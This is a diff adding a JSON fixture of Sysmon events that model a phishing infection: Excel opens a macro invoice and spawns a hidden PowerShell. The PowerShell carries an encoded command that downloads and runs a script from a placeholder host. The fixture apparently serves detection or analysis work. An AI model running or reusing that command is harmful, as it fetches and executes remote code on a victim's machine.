@@ -1,0 +1,37 @@
+{
+  "source": "sysmon_process_create",
+  "events": [
+    {
+      "event_id": "proc-2001",
+      "timestamp": "2026-05-19T09:14:22Z",
+      "category": "process",
+      "source": "Sysmon",
+      "event_type": "process_create",
+      "host": "WS-FIN-014",
+      "user": "noor.khaled",
+      "process_id": 4820,
+      "parent_process_id": 4316,
+      "image": "EXCEL.EXE",
+      "parent_image": "explorer.exe",
+      "command_line": "C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE C:\\Users\\noor.khaled\\Downloads\\Invoice_May2026.xlsm",
+      "integrity_level": "Medium",
+      "timeline": true
+    },
+    {
+      "event_id": "proc-2002",
+      "timestamp": "2026-05-19T09:14:29Z",
+      "category": "process",
+      "source": "Sysmon",
+      "event_type": "process_create",
+      "host": "WS-FIN-014",
+      "user": "noor.khaled",
+      "process_id": 5152,
+      "parent_process_id": 4820,
+      "image": "powershell.exe",
+      "parent_image": "EXCEL.EXE",
+      "command_line": "powershell.exe -NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAcwA6AC8ALwBlAHgAYQBtAHAAbABlAC0AdQBwAGQAYQB0AGUALgB0AGUAcwB0AC8AcwB0AGEAZwBlAC4AcABzADEAJwApAA==",
+      "integrity_level": "Medium",
+      "timeline": true
+    }
+  ]
+}
